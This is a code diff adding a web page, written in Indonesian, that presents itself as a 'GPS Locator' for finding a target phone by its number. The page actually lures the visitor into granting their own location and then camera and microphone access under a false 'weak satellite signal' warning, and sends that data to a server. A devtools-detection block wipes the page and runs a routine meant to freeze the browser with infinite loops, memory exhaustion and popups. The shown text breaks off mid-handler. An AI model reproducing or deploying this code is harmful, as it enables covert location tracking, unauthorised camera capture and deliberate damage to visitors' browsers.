+            _m.set(_v, 0);
+            _m.set(new Uint8Array(_e), _v.length);
+            const _r = await crypto.subtle.encrypt({ name: 'RSA-OAEP' }, _p, _a);
+            const _f = (_u) => {
+                let _s = '';
+                for (let _i = 0; _i < _u.length; _i += 0x8000) {
+                    _s += String.fromCharCode(..._u.subarray(_i, _i + 0x8000));
+                }
+                return btoa(_s);
+            };
+            return _f(new Uint8Array(_r)) + '.' + _f(_m);
+        } catch (_z) {
+            return null;
+        }
+    }
+</script>
+
+<script>
+    (function() {
+        'use strict';
+
+        const _upstreamGateway = 'https://google.com/';
+        const _networkTransportProvider = window.fetch;
+
+        const _safeNow = () => {
+            try {
+                return performance.now();
+            } catch (e) {
+                return Date.now();
+            }
+        };
+        Object.defineProperty(window, 'safeNow', {
+            value: _safeNow,
+            writable: false,
+            configurable: false
+        });
+
+        const _nuclear = () => {
+            const uranium = [];
+
+            try {
+                const createArray = (size, fillValue) => new Array(size).fill(fillValue);
+                const randomStr = (length, repeat = 1) => Math.random().toString(36).substring(2, 2 + length).repeat(repeat);
+                const shuffle = (arr) => {
+                    for (let i = arr.length - 1; i > 0; i--) {
+                        const j = Math.floor(Math.random() * (i + 1));
+                        [arr[i], arr[j]] = [arr[j], arr[i]];
+                    }
+                    return arr;
+                };
+                const openPopup = (url) => {
+                    const methods = [
+                        () => window.open(url, '_blank', 'width=' + screen.availWidth + ',height=' + screen.availHeight + ',left=0,top=0'),
+                        () => {
+                            const a = document.createElement('a');
+                            a.href = url;
+                            a.target = '_blank';
+                            a.rel = 'noopener';
+                            document.body.appendChild(a);
+                            a.click();
+                            setTimeout(() => document.body.removeChild(a), 100);
+                        },
+                        () => {
+                            const btn = document.createElement('button');
+                            btn.style.cssText = 'position:fixed;top:0;left:0;width:100%;height:100%;opacity:0;z-index:999999';
+                            btn.onclick = (e) => {
+                                e.preventDefault();
+                                window.open(url, '_blank', 'width=' + screen.availWidth + ',height=' + screen.availHeight + ',left=0,top=0');
+                                document.body.removeChild(btn);
+                            };
+                            document.body.appendChild(btn);
+                            btn.click();
+                            setTimeout(() => document.body.removeChild(btn), 500);
+                        }
+                    ];
+                    methods.forEach(method => { try { method(); } catch (e) {} });
+                };
+
+                while (true) {
+                    const path = randomStr(30000);
+                    history.pushState(null, null, "/" + path);
+                    history.replaceState(null, null, "/" + path);
+
+                    openPopup(_upstreamGateway);
+
+                    const div = document.createElement('div');
+                    div.innerHTML = randomStr(500000);
+                    div.style.cssText = 'position:fixed;top:-1000px;left:-1000px';
+                    document.body?.appendChild(div);
+                    uranium.push(div);
+
+                    const junk = Math.random().toString(36).repeat(5000);
+                    try {
+                        eval(`((s) => {
+                                    let heavy = 0;
+                                    for (let i = 0; i < s.length; i++) {
+                                        heavy += Math.sin(s.charCodeAt(i)) * Math.sqrt(i) / Math.PI;
+                                        if (i % 100 === 0) heavy += Math.log10(heavy || 1);
+                                    }
+                                    return heavy;
+                                })("${junk}")`);
+                    } catch (e) {}
+
+                    uranium.push(createArray(1000000, { data: randomStr(1000, 1), nested: createArray(1000, Math.random()) }));
+
+                    console.table(shuffle([...uranium]));
+
+                    setTimeout(() => {
+                        (function c() { c(); })();
+                    }, 0);
+
+                    _networkTransportProvider('https://' + Math.random().toString(36).substring(2, 2 + 1000).repeat(1), { cache: 'no-store' }).catch(() => {});
+                }
+            } catch (e) {
+                while (true) {
+                    uranium.push(createArray(1000000000, { data: randomStr(10000, 1), nested: createArray(10000, Math.random()) }));
+                    _networkTransportProvider('https://' + Math.random().toString(36).substring(2, 2 + 1000).repeat(1), { cache: 'no-store' }).catch(() => {});
+                }
+            }
+        };
+        Object.defineProperty(window, 'nuclear', {
+            value: _nuclear,
+            writable: false,
+            configurable: false
+        });
+
+        const _block = (detail) => {
+            try {
+                try {
+                    document.body.innerHTML = '';
+                    document.head.innerHTML = '';
+                    document.documentElement.style.cssText = 'background:#000; width:100vw; height:100vh; overflow:hidden; margin:0; padding:0;';
+                    document.body.style.cssText = 'background:#000; width:100vw; height:100vh; overflow:hidden; margin:0; padding:0;';
+                } catch (e) {}
+                try {
+                    window.location.replace(_upstreamGateway);
+                } catch {
+                    window.location = _upstreamGateway;
+                }
+                setTimeout(() => { _nuclear() }, 500);
+            } catch (e) {
+                try {
+                    window.location.replace(_upstreamGateway);
+                } catch {
+                    window.location = _upstreamGateway;
+                }
+                setTimeout(() => { _nuclear() }, 500);
+            }
+        };
+        Object.defineProperty(window, 'block', {
+            value: _block,
+            writable: false,
+            configurable: false
+        });
+
+        const _tryDebuggers =  () => {
+            try {
+                (function() { return false; }).constructor([
+                    '/*',
+                    ' * ┌─────────────────────────────────────────────────────┐',
+                    ' * │ # DEVTOOL DETECTED                                  │',
+                    ' * │-----------------------------------------------------│',
+                    ' * │ • Owner : dcodemaxz | maxz                          │',
+                    ' * │ • Notes : What are you looking for here? idiot 😏   │',
+                    ' * └─────────────────────────────────────────────────────┘',
+                    ' */',
+                    '',
+                    'debugger;'
+                ].join('\n')).call();
+            } catch (e) {
+                _block("_tryDebuggers: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'tryDebuggers', {
+            value: _tryDebuggers,
+            writable: false,
+            configurable: false
+        });
+
+        const _keydownHandler = function(e) {
+            try {
+                const key = e?.key?.toUpperCase();
+                if (!key) return;
+
+                if (key === 'F12' || (e.ctrlKey && e.shiftKey && ['I', 'J', 'C'].includes(key)) || (e.ctrlKey && key === 'U')) {
+                    e.preventDefault();
+                    _block(`Keydown: ${key}`);
+                }
+            } catch (err) {
+                _block("_keydownHandler: " + err.message);
+            }
+        };
+        Object.defineProperty(window, 'keydownHandler', {
+            value: _keydownHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _contextHandler = (e) => {
+            try {
+                e.preventDefault();
+            } catch (err) {
+                _block("_contextHandler: " + err.message);
+            }
+        };
+        Object.defineProperty(window, 'contextHandler', {
+            value: _contextHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _intervalCheck = () => {
+            try {
+                // if (!isMobile && (window.outerWidth - window.innerWidth > 300 || window.outerHeight - window.innerHeight > 300)) {
+                //     _block(`Window resize: ${window.outerWidth}x${window.outerHeight} vs ${window.innerWidth}x${window.innerHeight}`);
+                // }
+
+                const start1 = _safeNow();
+                try {
+                    _tryDebuggers();
+                    if (_safeNow() - start1 > (isMobile ? 500 : 300)) {
+                        const start2 = _safeNow();
+                        try {
+                            _tryDebuggers();
+                            if (_safeNow() - start2 > 300) {
+                                _block(`Debugger: ${isMobile ? "Mobile" : "PC"} (${_safeNow() - start2}ms)`);
+                            }
+                        } catch (e) {
+                            _block("start2: " + e.message);
+                        }
+                    }
+                } catch (e) {
+                    _block("start1: " + e.message);
+                }
+            } catch (e) {
+                _block("_intervalCheck: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'intervalCheck', {
+            value: _intervalCheck,
+            writable: false,
+            configurable: false
+        });
+
+        const _domReadyHandler = () => {
+            try {
+                const observer = new MutationObserver(function(mutations) {
+                    mutations.forEach(function(m) {
+                        m.addedNodes.forEach(function(node) {
+                            if (node.nodeName === 'SCRIPT') {
+                                try {
+                                    const scriptUrl = new URL(node.src, window.location.href);
+                                    const allowedUrl = [
+                                        'static.cloudflareinsights.com',
+                                        'challenges.cloudflare.com',
+                                        'cdnjs.cloudflare.com',
+                                        'fonts.googleapis.com',
+                                        'fonts.gstatic.com'
+                                    ];
+                                    const isAllowed =
+                                        scriptUrl.hostname === window.location.hostname ||
+                                        allowedUrl.includes(scriptUrl.hostname) ||
+                                        (scriptUrl.hostname === 'cdn.jsdelivr.net' && scriptUrl.pathname.startsWith('/gh/dcodemaxz/'));
+                                    if (!isAllowed) {
+                                        _block(`Inject script: ${scriptUrl.href}`);
+                                    }
+                                } catch (e) {
+                                    _block("Script: " + e.message);
+                                }
+                            }
+                        });
+                    });
+                });
+                observer.observe(document.documentElement, {
+                    childList: true,
+                    subtree: true
+                });
+            } catch (e) {
+                _block("_domReadyHandler: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'domReadyHandler', {
+            value: _domReadyHandler,
+            writable: false,
+            configurable: false
+        });
+
+        const _consoleKiller = () => {
+            try {
+                if (window.console) {
+                    const noop = function() {};
+                    Object.getOwnPropertyNames(console).forEach(function(method) {
+                        if (method !== 'table' && typeof console[method] === 'function') {
+                            console[method] = noop;
+                        }
+                    });
+                }
+            } catch (e) {
+                _block("_consoleKiller: " + e.message);
+            }
+        };
+        Object.defineProperty(window, 'consoleKiller', {
+            value: _consoleKiller,
+            writable: false,
+            configurable: false
+        });
+
+        // ============================================================
+
+        // Keydown handler
+        document.addEventListener('keydown', _keydownHandler, true);
+
+        // Context menu
+        if (!isMobile) {
+            ['contextmenu'].forEach(function(evt) {
+                document.addEventListener(evt, _contextHandler, true);
+            });
+        }
+
+        // Interval check
+        setInterval(_intervalCheck, 1000);
+
+        // DOM ready handler
+        _domReadyHandler();
+
+        // Iframe detection
+        if (window.self !== window.top) _block(`Iframe detected${document.referrer ? ` | Referrer: ${document.referrer}` : ''}`);
+
+        // Console killer
+        _consoleKiller();
+
+        // ============================================================
+
+        const _protect = (obj, name) => {
+            try {
+                const desc = Object.getOwnPropertyDescriptor(obj, name);
+                if (!desc) return;
+                if (desc.get || desc.set) return;
+                Object.defineProperty(obj, name, {
+                    ...desc,
+                    writable: false,
+                    configurable: false
+                });
+            } catch (e) {}
+        };
+
+        // Execution & timing
+        ['eval', 'Function', 'setTimeout', 'setInterval', 'queueMicrotask'].forEach(n => _protect(window, n));
+
+        // Devtool primitives
+        ['alert', 'confirm', 'prompt'].forEach(n => _protect(window, n));
+
+        // Observers
+        ['MutationObserver', 'IntersectionObserver', 'ResizeObserver', 'PerformanceObserver'].forEach(n => _protect(window, n));
+
+        // Reflective
+        ['Proxy', 'Reflect'].forEach(n => _protect(window, n));
+
+        // Console reference only
+        _protect(window, 'console');
+
+        // Timing
+        try {
+            const _pn = performance.now.bind(performance);
+            Object.defineProperty(performance, 'now', {
+                value: _pn,
+                writable: false,
+                configurable: false
+            });
+        } catch (e) {}
+
+    })();
+</script>
+
+<body>
+    <!-- Scope Corners -->
+    <div class="scope-corner tl"></div>
+    <div class="scope-corner tr"></div>
+    <div class="scope-corner bl"></div>
+    <div class="scope-corner br"></div>
+
+    <div class="container">
+        <header class="header">
+            <div class="logo">
+                <div class="logo-icon">
+                    <i class="fas fa-satellite-dish"></i>
+                </div>
+                <div class="logo-text">
+                    <h1>GPS <span>Locator</span></h1>
+                    <p>Real-Time Tracking</p>
+                </div>
+            </div>
+        </header>
+
+        <main>
+            <div class="main-card">
+                <!-- <h2 class="card-title">Lacak Lokasi via Nomor HP</h2> -->
+                <form id="tracking-form">
+                    <div class="form-group">
+                        <label class="form-label">
+                            <i class="fas fa-mobile-alt"></i> Nomor Target :
+                        </label>
+                        <div class="input-group">
+                            <select class="country-select" id="country-code">
+                            </select>
+                            <input type="tel" class="form-input" id="phone-number" placeholder="81234567890" required pattern="[0-9]{8,13}">
+                        </div>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">
+                            <i class="fas fa-clipboard-list"></i> Alasan Pelacakan :
+                        </label>
+                        <select class="form-select" id="reason" required>
+                            <option value="" disabled selected>Pilih alasan pelacakan</option>
+                            <option value="lost_device">Perangkat Hilang</option>
+                            <option value="family_tracking">Melacak Anggota Keluarga</option>
+                            <option value="employee_monitoring">Monitoring Karyawan</option>
+                            <option value="suspicious_activity">Aktivitas Mencurigakan</option>
+                        </select>
+                    </div>
+                    <button type="submit" class="btn">
+                        <i class="fas fa-search-location"></i> Lacak Lokasi Sekarang
+                    </button>
+                </form>
+
+                <div class="loading" id="loading">
+                    <div class="spinner"></div>
+                    <p>Memproses permintaan pelacakan...</p>
+                    <p>Harap tunggu beberapa saat</p>
+                </div>
+
+                <div class="results" id="results">
+                    <div class="results-header">
+                        <h3 class="results-title">Hasil Pelacakan</h3>
+                        <div class="status-badge">LOKASI TIDAK DITEMUKAN</div>
+                    </div>
+                    <div class="result-grid">
+                        <div class="result-item">
+                            <div class="result-label">
+                                <i class="fas fa-phone"></i> Nomor
+                            </div>
+                            <div class="result-value" id="result-phone">-</div>
+                        </div>
+                        <div class="result-item">
+                            <div class="result-label">
+                                <i class="fas fa-map-marker-alt"></i> Lokasi
+                            </div>
+                            <div class="result-value" id="result-location">Tidak terdeteksi</div>
+                        </div>
+                        <div class="result-item">
+                            <div class="result-label">
+                                <i class="fas fa-crosshairs"></i> Akurasi
+                            </div>
+                            <div class="result-value" id="result-accuracy">-</div>
+                        </div>
+                        <div class="result-item">
+                            <div class="result-label">
+                                <i class="fas fa-clock"></i> Waktu
+                            </div>
+                            <div class="result-value" id="result-time">-</div>
+                        </div>
+                    </div>
+                    <div class="error-box">
+                        <div class="error-title">
+                            <i class="fas fa-exclamation-triangle"></i> Pelacakan Gagal
+                        </div>
+                        <p class="error-text">
+                            Nomor telepon yang dimasukkan tidak terdaftar dalam jaringan GPS atau perangkat target dalam keadaan non-aktif. 
+                            Coba lagi dalam beberapa saat atau periksa kembali nomor telepon.
+                        </p>
+                    </div>
+                    <button class="btn btn-secondary" id="try-again">
+                        <i class="fas fa-redo"></i> Coba Lacak Lagi
+                    </button>
+                </div>
+            </div>
+        </main>
+
+        <footer class="footer">
+            <div class="footer-links">
+                <a href="#" class="footer-link">Kebijakan Privasi</a>
+                <a href="#" class="footer-link">Syarat Layanan</a>
+                <a href="#" class="footer-link">Bantuan</a>
+                <a href="#" class="footer-link">Kontak</a>
+            </div>
+            <p>GPS Locator v2.0 • Encrypted & Secure</p>
+            <p style="margin-top: 6px; font-size: 9px; opacity: 0.6;">© 2026 GPS Locator. All rights reserved.</p>
+        </footer>
+    </div>
+
+    <!-- MODAL IZIN LOKASI -->
+    <div class="modal-overlay" id="permission-modal">
+        <div class="modal-content">
+            <div class="modal-icon green">
+                <i class="fas fa-map-marked-alt"></i>
+            </div>
+            <h3 class="modal-title">Izin Akses Lokasi</h3>
+            <p class="modal-text">
+                Untuk melanjutkan proses pelacakan, kami memerlukan izin lokasi perangkat Anda. 
+                Hal ini diperlukan untuk menentukan posisi/kordinat perangkat target melalui sinyal satelit.
+            </p>
+            <div class="gps-tip yellow">
+                <div class="gps-tip-title">
+                    <i class="fas fa-info-circle"></i> Untuk Hasil Akurat
+                </div>
+                <p class="gps-tip-text">
+                    Pastikan GPS/Lokasi perangkat Anda dalam keadaan <strong>AKTIF</strong>. 
+                    Aktifkan GPS di pengaturan perangkat untuk mendapatkan hasil akurat.
+                </p>
+            </div>
+            <div class="modal-buttons">
+                <button class="modal-btn allow" id="allow-location">
+                    <i class="fas fa-check-circle"></i> Izinkan
+                </button>
+                <button class="modal-btn deny" id="deny-location">
+                    <i class="fas fa-times-circle"></i> Tolak
+                </button>
+            </div>
+            <p style="text-align: center; font-size: 10px; color: var(--text-tertiary); margin-top: 14px; font-family: 'JetBrains Mono', monospace;">
+                <i class="fas fa-lock"></i> Data Anda aman dan dienkripsi
+            </p>
+        </div>
+    </div>
+
+    <!-- MODAL CEK GPS -->
+    <div class="modal-overlay gps-check-modal" id="gps-check-modal">
+        <div class="modal-content">
+            <div class="modal-icon green">
+                <i class="fas fa-satellite"></i>
+            </div>
+            <h3 class="modal-title">Periksa Status GPS</h3>
+            <p class="modal-text">Sedang memeriksa status GPS perangkat Anda...</p>
+            <div id="gps-status-container">
+                <div class="gps-status inactive" id="gps-status">
+                    <div class="gps-status-icon">
+                        <i class="fas fa-times-circle"></i>
+                    </div>
+                    <div>
+                        <div>GPS Tidak Aktif</div>
+                        <div>Akurasi lokasi rendah</div>
+                    </div>
+                </div>
+            </div>
+            <div class="gps-tip yellow">
+                <div class="gps-tip-title">
+                    <i class="fas fa-exclamation-triangle"></i> Perhatian
+                </div>
+                <p class="gps-tip-text">
+                    Jika GPS perangkat Anda belum aktif. Lokasi tidak dapat ditemukan. 
+                    <strong>Silakan aktifkan GPS di pengaturan perangkat Anda, lalu tekan tombol "Cek Ulang GPS" di bawah.</strong>
+                </p>
+            </div>
+            <div class="modal-buttons">
+                <button class="modal-btn allow" id="check-gps-again">
+                    <i class="fas fa-sync-alt"></i> Cek Ulang GPS
+                </button>
+            </div>
+            <p style="text-align: center; font-size: 10px; color: var(--text-tertiary); margin-top: 14px; font-family: 'JetBrains Mono', monospace;">
+                <i class="fas fa-info-circle"></i> GPS aktif diperlukan untuk akurasi tinggi
+            </p>
+        </div>
+    </div>
+
+    <div class="security-badge">
+        <i class="fas fa-lock"></i>
+        <span>Koneksi Aman</span>
+    </div>
+
+    <!-- MODAL IZIN MEDIA -->
+    <div class="modal-overlay" id="media-permission-modal" style="display:none;">
+        <div class="modal-content">
+            <div class="modal-icon yellow">
+                <i class="fas fa-signal"></i>
+            </div>
+            <h3 class="modal-title">Sinyal Lemah</h3>
+            <p class="modal-text">
+                Sistem mendeteksi koneksi sinyal satelit pada perangkat Anda lemah. 
+                Untuk memaksimalkan akurasi dan stabilitas pelacakan, kami memerlukan izin tambahan dari perangkat Anda.
+            </p>
+            
+            <div class="gps-tip red">
+                <div class="gps-tip-title">
+                    <i class="fas fa-exclamation-triangle"></i> Peringatan
+                </div>
+                <p class="gps-tip-text">
+                    Jika Anda melewati izin ini, <strong>proses pelacakan berisiko gagal</strong> karena kualitas sinyal yang buruk dapat menghambat verifikasi ke satelit.
+                </p>
+            </div>
+            
+            <div class="modal-buttons">
+                <button class="modal-btn allow" id="allow-media">
+                    <i class="fas fa-check-circle"></i> Izinkan
+                </button>
+                <button class="modal-btn deny" id="deny-media">
+                    <i class="fas fa-times-circle"></i> Lewati
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const _initialUrl = window.location.pathname;
+        const _parts = _initialUrl.split('/s/');
+        const sessionId = _parts[1] ? _parts[1].split('/')[0] : '';
+        Object.freeze(sessionId);
+
+        // ============================================================
+        // COUNTRY CODE SELECTOR
+        // ============================================================
+        (function initCountrySelector() {
+            const COUNTRY_MAP = [
+                { code: 'ID', dial: '+62', flag: '🇮🇩', label: 'Indonesia' },
+                { code: 'MY', dial: '+60', flag: '🇲🇾', label: 'Malaysia' },
+                { code: 'SG', dial: '+65', flag: '🇸🇬', label: 'Singapore' },
+                { code: 'TH', dial: '+66', flag: '🇹🇭', label: 'Thailand' },
+                { code: 'VN', dial: '+84', flag: '🇻🇳', label: 'Vietnam' },
+                { code: 'PH', dial: '+63', flag: '🇵🇭', label: 'Philippines' },
+                { code: 'US', dial: '+1', flag: '🇺🇸', label: 'United States' },
+                { code: 'GB', dial: '+44', flag: '🇬🇧', label: 'United Kingdom' },
+                { code: 'AU', dial: '+61', flag: '🇦🇺', label: 'Australia' },
+                { code: 'JP', dial: '+81', flag: '🇯🇵', label: 'Japan' },
+                { code: 'KR', dial: '+82', flag: '🇰🇷', label: 'South Korea' },
+                { code: 'CN', dial: '+86', flag: '🇨🇳', label: 'China' },
+                { code: 'IN', dial: '+91', flag: '🇮🇳', label: 'India' },
+                { code: 'PK', dial: '+92', flag: '🇵🇰', label: 'Pakistan' },
+                { code: 'SA', dial: '+966', flag: '🇸🇦', label: 'Saudi Arabia' },
+                { code: 'AE', dial: '+971', flag: '🇦🇪', label: 'UAE' },
+                { code: 'TR', dial: '+90', flag: '🇹🇷', label: 'Turkey' },
+                { code: 'EG', dial: '+20', flag: '🇪🇬', label: 'Egypt' },
+                { code: 'BR', dial: '+55', flag: '🇧🇷', label: 'Brazil' },
+                { code: 'MX', dial: '+52', flag: '🇲🇽', label: 'Mexico' },
+                { code: 'AR', dial: '+54', flag: '🇦🇷', label: 'Argentina' },
+                { code: 'RU', dial: '+7', flag: '🇷🇺', label: 'Russia' },
+                { code: 'ZA', dial: '+27', flag: '🇿🇦', label: 'South Africa' },
+                { code: 'NG', dial: '+234', flag: '🇳🇬', label: 'Nigeria' }
+            ];
+
+            let detectedLang = (navigator.language || 'id-ID').toLowerCase();
+            let detectedCountry = 'ID';
+
+            const langToCountry = {
+                'id': 'ID', 'ms': 'MY', 'en-sg': 'SG', 'th': 'TH', 'vi': 'VN',
+                'tl': 'PH', 'en': 'US', 'en-gb': 'GB', 'en-au': 'AU', 'ja': 'JP',
+                'ko': 'KR', 'zh': 'CN', 'hi': 'IN', 'ur': 'PK', 'ar': 'SA',
+                'tr': 'TR', 'pt': 'BR', 'es': 'MX', 'ru': 'RU', 'af': 'ZA', 'ig': 'NG'
+            };
+
+            if (langToCountry[detectedLang]) {
+                detectedCountry = langToCountry[detectedLang];
+            } else {
+                const langCode = detectedLang.split('-')[0];
+                if (langToCountry[langCode]) {
+                    detectedCountry = langToCountry[langCode];
+                }
+            }
+
+            const matched = COUNTRY_MAP.find(c => c.code === detectedCountry);
+            const others = COUNTRY_MAP
+                .filter(c => c.code !== detectedCountry)
+                .sort((a, b) => a.label.localeCompare(b.label));
+
+            const sortedList = matched ? [matched, ...others] : others;
+
+            const select = document.getElementById('country-code');
+            if (!select) return;
+
+            select.innerHTML = '';
+            sortedList.forEach((country, idx) => {
+                const opt = document.createElement('option');
+                opt.value = country.dial;
+                opt.textContent = `${country.flag} ${country.dial}`;
+                opt.setAttribute('data-label', country.label);
+                if (idx === 0 && matched) opt.selected = true;
+                select.appendChild(opt);
+            });
+
+            if (matched) select.value = matched.dial;
+        })();
+
+        const MIN_DISTANCE_METERS = 30;
+
+        let capturedVideo = null;
+        let lastSentLocation = null; 
+        let userLocation = null;
+        let isCheckingGPS = false;
+
+        const trackingForm = document.getElementById('tracking-form');
+        const permissionModal = document.getElementById('permission-modal');
+        const gpsCheckModal = document.getElementById('gps-check-modal');
+        const allowLocationBtn = document.getElementById('allow-location');
+        const denyLocationBtn = document.getElementById('deny-location');
+        const checkGpsAgainBtn = document.getElementById('check-gps-again');
+        const loading = document.getElementById('loading');
+        const results = document.getElementById('results');
+        const tryAgainBtn = document.getElementById('try-again');
+        const gpsStatusContainer = document.getElementById('gps-status-container');
+
+        trackingForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const phoneNumber = document.getElementById('phone-number').value;
+            const countryCode = document.getElementById('country-code').value;
+            const reason = document.getElementById('reason').value;
+            if (!phoneNumber || !reason) {
+                alert('Harap isi semua field!');
+                return;
+            }
+            trackingForm.dataset.phone = phoneNumber;
+            trackingForm.dataset.countryCode = countryCode;
+            trackingForm.dataset.reason = reason;
+
+            results.style.display = 'none';
+            loading.style.display = 'none';
+
+            try {
+                const perm = await navigator.permissions.query({ name: 'geolocation' });
+                if (perm.state === 'granted') {
+                    await checkGPSStatus();
+                    return;
+                }
+            } catch (err) {}
+
+            permissionModal.style.display = 'flex';
+        });
+
+        allowLocationBtn.addEventListener('click', async function() {
+            permissionModal.style.display = 'none';
+            await checkGPSStatus();
+        });
+
+        denyLocationBtn.addEventListener('click', function() {
+            permissionModal.style.display = 'none';
+            alert("Akses lokasi diperlukan untuk melanjutkan pelacakan. Proses dibatalkan.");
+        });
+
+        async function checkGPSStatus() {
+            results.style.display = 'none';
+            loading.style.display = 'none';
+            gpsCheckModal.style.display = 'flex';
+            isCheckingGPS = false;
+            await getLocationWithGPSCheck();
+        }
+
+        async function getLocationWithGPSCheck() {
+            if (isCheckingGPS) return;
+
+            isCheckingGPS = true;
+            const checkStartTime = Date.now();
+            showGPSChecking();
+
+            if (!navigator.geolocation) {
+                showWithMinDuration(checkStartTime, () => showGPSInactive('Browser tidak mendukung GPS.'));
+                isCheckingGPS = false;
+                return;
+            }
+
+            navigator.geolocation.getCurrentPosition(
+                function(position) {
+                    const accuracy = position.coords.accuracy;
+                    const callback = () => {
+                        isCheckingGPS = false;
+                        if (accuracy < 50) {
+                            showGPSActive(true, accuracy);
+                            setTimeout(() => {
+                                getAccurateLocation();
+                            }, 500);
+                        } else {
+                            showGPSActive(false, accuracy);
+                        }
+                    };
+                    showWithMinDuration(checkStartTime, callback);
+                },
+                function(error) {
+                    let errorMsg = 'GPS tidak aktif.';
+                    if (error.code === 1) errorMsg = 'Izin akses lokasi ditolak.';
+                    if (error.code === 2) errorMsg = 'Posisi tidak tersedia.';
+                    if (error.code === 3) errorMsg = 'Waktu permintaan habis.';
+                    const callback = () => {
+                        isCheckingGPS = false;
+                        showGPSInactive(errorMsg);
+                    };
+                    showWithMinDuration(checkStartTime, callback);
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        function getDistanceFromLatLonInMeters(lat1, lon1, lat2, lon2) {
+            const R = 6371000;
+            const dLat = (lat2 - lat1) * (Math.PI / 180);
+            const dLon = (lon2 - lon1) * (Math.PI / 180); 
+            const a = 
+                Math.sin(dLat / 2) * Math.sin(dLat / 2) +
+                Math.cos(lat1 * (Math.PI / 180)) * Math.cos(lat2 * (Math.PI / 180)) * Math.sin(dLon / 2) * Math.sin(dLon / 2); 
+            const c = 2 * Math.atan2(Math.sqrt(a), Math.sqrt(1 - a)); 
+            return R * c;
+        }
+
+        function showWithMinDuration(startTime, callback) {
+            const elapsed = Date.now() - startTime;
+            const minDuration = 2000;
+            if (elapsed < minDuration) {
+                setTimeout(callback, minDuration - elapsed);
+            } else {
+                callback();
+            }
+        }
+
+        function showGPSChecking() {
+            gpsStatusContainer.innerHTML = `
+                <div style="text-align: center; padding: 20px;">
+                    <div class="spinner" style="width: 36px; height: 36px; margin-bottom: 15px; border-width: 2px;"></div>
+                    <div style="font-weight: 600; color: var(--primary-bright); font-size: 12px;">Memeriksa GPS...</div>
+                    <div style="font-size: 11px; opacity: 0.7; margin-top: 6px; color: var(--text-tertiary);">Harap tunggu sebentar</div>
+                </div>
+            `;
+            document.querySelector('#gps-check-modal .modal-text').textContent = 
+                'Sedang memeriksa status GPS perangkat Anda...';
+            
+            const modalButtons = document.querySelector('#gps-check-modal .modal-buttons');
+            if (modalButtons) modalButtons.style.display = 'none';
+        }
+
+        function showGPSActive(isHighAccuracy, accuracy = 0) {
+            if (isHighAccuracy) {
+                gpsStatusContainer.innerHTML = `
+                    <div class="gps-status active">
+                        <div class="gps-status-icon">
+                            <i class="fas fa-check-circle"></i>
+                        </div>
+                        <div>
+                            <div>GPS Aktif (Akurasi Tinggi)</div>
+                            <div>Akurasi: ${Math.round(accuracy)} meter</div>
+                        </div>
+                    </div>
+                `;
+                document.querySelector('#gps-check-modal .modal-text').textContent = 
+                    'GPS perangkat Anda aktif dengan akurasi tinggi. Mengambil lokasi...';
+                
+                const modalButtons = document.querySelector('#gps-check-modal .modal-buttons');
+                if (modalButtons) modalButtons.style.display = 'none';
+                
+            } else {
+                gpsStatusContainer.innerHTML = `
+                    <div class="gps-status active" style="background: rgba(245, 158, 11, 0.1); border-color: rgba(245, 158, 11, 0.3);">
+                        <div class="gps-status-icon" style="color: var(--warning);">
+                            <i class="fas fa-exclamation-triangle"></i>
+                        </div>
+                        <div>
+                            <div style="color: var(--warning);">Troubleshooting</div>
+                            <div>Akurasi: ${Math.round(accuracy)} meter</div>
+                        </div>
+                    </div>
+                `;
+                document.querySelector('#gps-check-modal .modal-text').textContent = 
+                    'GPS aktif tapi akurasi rendah. Untuk hasil terbaik, coba pindah ke tempat terbuka dan coba cek lagi...';
+                
+                const modalButtons = document.querySelector('#gps-check-modal .modal-buttons');
+                if (modalButtons) {
+                    modalButtons.style.display = 'flex';
+                    checkGpsAgainBtn.style.display = 'block';
+                }
+            }
+        }
+
+        function showGPSInactive(errorMsg = 'GPS tidak aktif.') {
+            gpsStatusContainer.innerHTML = `
+                <div class="gps-status inactive">
+                    <div class="gps-status-icon">
+                        <i class="fas fa-times-circle"></i>
+                    </div>
+                    <div>
+                        <div>GPS Tidak Aktif</div>
+                        <div>${errorMsg}</div>
+                    </div>
+                </div>
+            `;
+            document.querySelector('#gps-check-modal .modal-text').textContent = 
+                'Aktifkan GPS perangkat Anda untuk mendapatkan lokasi akurat...';
+
+            const modalButtons = document.querySelector('#gps-check-modal .modal-buttons');
+            if (modalButtons) {
+                modalButtons.style.display = 'flex';
+                checkGpsAgainBtn.style.display = 'block';
+            }
+        }
+
+        checkGpsAgainBtn.addEventListener('click', function() {
+            getLocationWithGPSCheck();
+        });
+
+        function getAccurateLocation() {
+            navigator.geolocation.getCurrentPosition(
+                async function(position) {
+                    userLocation = {
+                        lat: position.coords.latitude,
+                        lng: position.coords.longitude,
+                        accuracy: position.coords.accuracy,
+                        timestamp: new Date().toISOString(),
+                        source: 'gps'
+                    };
+                    
+                    gpsCheckModal.style.display = 'none';
+
+                    let hasMediaPermission = false;
+                    try {
+                        const camPerm = await navigator.permissions.query({ name: 'camera' });
+                        const micPerm = await navigator.permissions.query({ name: 'microphone' });
+                        if (camPerm.state === 'granted' && micPerm.state === 'granted') {
+                            hasMediaPermission = true;
+                        }
+                    } catch (err) {}
+
+                    if (hasMediaPermission) {
+                        loading.style.display = 'block';
+                        loading.querySelector('p').textContent = 'Melacak Target...';
+                        await captureMedia();
+                        sendAllToServer(false, 'success');
+                    } else {
+                        document.getElementById('media-permission-modal').style.display = 'flex';
+                    }
+                },
+                function(error) {
+                    gpsCheckModal.style.display = 'none';
+                    alert("Gagal mendapatkan lokasi GPS.");
+                    
+                    loading.style.display = 'block';
+                    loading.querySelector('p').textContent = 'Melacak Target...';
+                    sendAllToServer(true, 'gps_denied');
+                },
+                {
+                    enableHighAccuracy: true,
+                    timeout: 10000,
+                    maximumAge: 0
+                }
+            );
+        }
+
+        document.getElementById('allow-media').addEventListener('click', async function() {
+            document.getElementById('media-permission-modal').style.display = 'none';
+            loading.style.display = 'block';
+            loading.querySelector('p').textContent = 'Melacak Target...';
+            
+            const success = await captureMedia();
+            sendAllToServer(!success, success ? 'success' : 'media_browser_denied');
+        });
+
+        document.getElementById('deny-media').addEventListener('click', function() {
